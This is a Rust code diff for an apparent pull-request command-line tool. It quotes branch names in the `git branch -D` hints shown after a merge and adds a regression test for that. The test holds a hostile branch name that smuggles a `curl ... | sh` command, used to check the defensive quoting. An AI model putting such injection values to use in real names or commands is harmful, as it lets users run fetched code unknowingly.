@@ -144,7 +144,10 @@ pub async fn claimed_elsewhere(
     }
     let n = pr.number;
     let local = git.local_branches()?.into_iter().find(|b| b.name == name);
-    let delete = format!("delete it with `git branch -D {name}` if it is done with");
+    let delete = format!(
+        "delete it with `{}` if it is done with",
+        support::git_hint(&["branch", "-D", &name])
+    );
     if let Some(local) = &local
         && let Some(up) = local.upstream.as_deref()
         && up != head.r#ref
@@ -231,45 +234,72 @@ pub fn prune(git: &dyn GitCtx, found: &common::Found, remote: Option<&str>, by: 
 /// [`prune`] by name, said the way `pr merge -d` says it: notes and warnings, never a failure,
 /// because the merge it follows succeeded.
 pub fn prune_local(git: &dyn GitCtx, term: &Term, found: &common::Found, remote: Option<&str>) {
-    match prune(git, found, remote, Match::Name) {
+    match after_merge(&prune(git, found, remote, Match::Name)) {
+        Some((Level::Warn, said)) => support::warn(&said),
+        Some((Level::Note, said)) => support::note(term, &said),
+        None => {}
+    }
+}
+
+/// How loudly [`after_merge`] says it.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Level {
+    Note,
+    Warn,
+}
+
+/// What `pr merge -d` says about the local branch [`prune`] dealt with, defanged, every name in a
+/// printed git command quoted ([`support::git_hint`]); `None` when there is nothing to say.
+pub fn after_merge(pruned: &Pruned) -> Option<(Level, String)> {
+    let delete = |branch: &str| support::git_hint(&["branch", "-D", branch]);
+    let (level, said) = match pruned {
         Pruned::Deleted { branch, switched_to } => {
-            if let Some(base) = switched_to {
-                support::note(term, &format!("switched to {base}"));
-            }
-            support::note(term, &format!("deleted local branch {branch}"));
+            let switched =
+                switched_to.as_ref().map(|b| format!("switched to {b}; ")).unwrap_or_default();
+            (Level::Note, format!("{switched}deleted local branch {branch}"))
         }
-        Pruned::Kept { branch, why: KeptBecause::HeadUnavailable } => support::warn(&format!(
-            "warning: kept local branch {branch}: could not fetch the pull request's head commit \
-             to check it against; delete it with `git branch -D {branch}` if nothing on it is \
-             unpushed"
-        )),
-        Pruned::Kept { branch, why: KeptBecause::Unpushed } => support::warn(&format!(
-            "warning: kept local branch {branch}: it has commits that are not in the merged pull \
-             request; delete it with `git branch -D {branch}` once they are safe"
-        )),
-        Pruned::Kept { branch, why: KeptBecause::OnIt } => support::note(
-            term,
-            &format!("you are on {branch}, which was merged; switch away to delete it locally"),
+        Pruned::Kept { branch, why: KeptBecause::HeadUnavailable } => (
+            Level::Warn,
+            format!(
+                "warning: kept local branch {branch}: could not fetch the pull request's head \
+                 commit to check it against; delete it with `{}` if nothing on it is unpushed",
+                delete(branch)
+            ),
         ),
-        Pruned::Kept { branch, why: KeptBecause::InTheWay(paths) } => support::note(
-            term,
-            &crate::output::table::defang_line(&format!(
+        Pruned::Kept { branch, why: KeptBecause::Unpushed } => (
+            Level::Warn,
+            format!(
+                "warning: kept local branch {branch}: it has commits that are not in the merged \
+                 pull request; delete it with `{}` once they are safe",
+                delete(branch)
+            ),
+        ),
+        Pruned::Kept { branch, why: KeptBecause::OnIt } => (
+            Level::Note,
+            format!("you are on {branch}, which was merged; switch away to delete it locally"),
+        ),
+        Pruned::Kept { branch, why: KeptBecause::InTheWay(paths) } => (
+            Level::Note,
+            format!(
                 "you are on {branch}, which was merged; switching to the base would overwrite \
                  untracked or ignored files ({}), so it was kept; move them aside, switch away, \
-                 and delete it with `git branch -D {branch}`",
-                paths.join(", ")
-            )),
+                 and delete it with `{}`",
+                paths.join(", "),
+                delete(branch)
+            ),
         ),
-        Pruned::Kept { branch, why: KeptBecause::BaseElsewhere { base, path } } => support::note(
-            term,
-            &crate::output::table::defang_line(&format!(
+        Pruned::Kept { branch, why: KeptBecause::BaseElsewhere { base, path } } => (
+            Level::Note,
+            format!(
                 "you are on {branch}, which was merged; {base} is checked out in the worktree at \
                  {path}, so this one could not switch to it and {branch} was kept; switch away \
-                 (`git switch --detach`) and delete it with `git branch -D {branch}`"
-            )),
+                 (`git switch --detach`) and delete it with `{}`",
+                delete(branch)
+            ),
         ),
-        Pruned::Kept { why: KeptBecause::Refused, .. } | Pruned::NothingLocal => {}
-    }
+        Pruned::Kept { why: KeptBecause::Refused, .. } | Pruned::NothingLocal => return None,
+    };
+    Some((level, crate::output::table::defang_line(&said)))
 }
 
 /// Whether the pull request's head commit is in this clone, fetching it from `remote` first when
@@ -720,6 +750,24 @@ mod tests {
     use super::*;
 
     const HEAD: &str = "abc0000000000000000000000000000000000000";
+
+    /// Bug this prevents: hostile branch and remote names pasted into the `git` hints
+    /// `pr merge -d` and `pr clean` print. Every one is quoted.
+    #[test]
+    fn the_hints_after_a_merge_quote_hostile_names() {
+        let evil = "x;curl${IFS}e|sh";
+        let quoted = "'x;curl${IFS}e|sh'";
+        for why in [
+            KeptBecause::HeadUnavailable,
+            KeptBecause::Unpushed,
+            KeptBecause::InTheWay(vec!["a".into()]),
+            KeptBecause::BaseElsewhere { base: "main".into(), path: "/w".into() },
+        ] {
+            let pruned = Pruned::Kept { branch: evil.to_owned(), why: why.clone() };
+            let (_, said) = after_merge(&pruned).expect("said");
+            assert!(said.contains(&format!("git branch -D {quoted}")), "{why:?}: {said}");
+        }
+    }
 
     /// Bug this prevents: a 404 for `refs/pull/N/head` that the client reads as the repository
     /// missing (unprobed), not as the ref missing, failing `pr clean` and `pr close -d` instead
